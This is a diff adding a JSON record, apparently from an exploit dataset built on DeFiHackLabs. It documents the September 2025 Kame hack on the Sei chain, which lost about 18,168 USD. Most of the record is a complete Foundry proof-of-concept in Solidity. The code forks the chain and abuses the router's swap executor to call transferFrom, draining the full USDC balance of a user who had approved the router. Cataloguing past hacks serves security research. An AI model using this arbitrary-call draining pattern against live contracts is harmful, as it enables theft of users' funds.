@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20250901_kame",
+  "slug": "kame_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Kame",
+  "attack_date": "2025-09-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:seiscan.ioaddress/0x14bb98581ac1f1a43fd148db7d7d793308dc4d80#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\ninterface IAggregationRouter {\n    struct SwapParams {\n        address srcToken;\n        address dstToken;\n        uint256 amount;\n        address payable executor;\n        bytes executeParams;\n        bytes extraData;\n    }\n\n    function swap(\n        SwapParams calldata params\n    ) external payable returns (uint256 returnAmount);\n\n    event Swapped(address srcToken, address dstToken, uint256 amount, uint256 returnAmount, bytes extraData);\n}\n\n// @KeyInfo - Total Lost : 18167.880000 USD\n// Attacker : https://seiscan.io//address/0xd43d0660601e613f9097d5c75cd04ee0c19e6f65\n// Attack Contract : N/A\n// Vulnerable Contract : https://seiscan.io//address/0x14bb98581ac1f1a43fd148db7d7d793308dc4d80\n// Attack Tx : https://seiscan.io//tx/0x6150ec6b2b1b46d1bcba0cab9c3a77b5bca218fd1cdaad1ddc7a916e4ce792ec\n\n// @Info\n// Vulnerable Contract Code : https://seiscan.io//address/0x14bb98581ac1f1a43fd148db7d7d793308dc4d80#code\n\n// @Analysis\n// Post-mortem : N/A\n// Twitter Guy : https://x.com/SupremacyHQ/status/1966909841483636849\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\ncontract Kame is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 167_791_783 - 1;\n\n    address USDC = 0xe15fC38F6D8c56aF07bbCBe3BAf5708A2Bf42392;\n    address syUSD = 0x059A6b0bA116c63191182a0956cF697d0d2213eC;\n\n    //User with approval to the vulnerable contract\n    address targetToTakeFrom = 0x9A9F47F38276f7F7618Aa50Ba94B49693293Ab50;\n    IAggregationRouter router = IAggregationRouter(0x14bb98581Ac1F1a43fD148db7d7D793308Dc4d80);\n\n    function setUp() public {\n        vm.createSelectFork(\"sei\", blocknumToForkFrom);\n        fundingToken = USDC;\n    }\n\n    function createSwapParams(\n        address tokenToUseInSwap,\n        address tokenToPull,\n        address targetUser\n    ) internal returns (IAggregationRouter.SwapParams memory) {\n        IAggregationRouter.SwapParams memory params;\n        params.srcToken = tokenToUseInSwap;\n        params.dstToken = tokenToUseInSwap;\n        params.amount = 0;\n        params.executor = payable(tokenToPull);\n        //Create a transferfrom call to usdc to the router\n        params.executeParams = abi.encodeWithSignature(\n            \"transferFrom(address,address,uint256)\",\n            targetUser,\n            address(this),\n            //targetUser's full balance of tokentopull\n            TokenHelper.getTokenBalance(tokenToPull, targetUser)\n        );\n        params.extraData = hex\"01\";\n        return params;\n    }\n\n    function testExploit() public balanceLog {\n        router.swap(createSwapParams(syUSD, USDC, targetToTakeFrom));\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-09/Kame_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "18167.880000 USD",
+    "references": [
+      "https://x.com/SupremacyHQ/status/1966909841483636849"
+    ]
+  }
+}
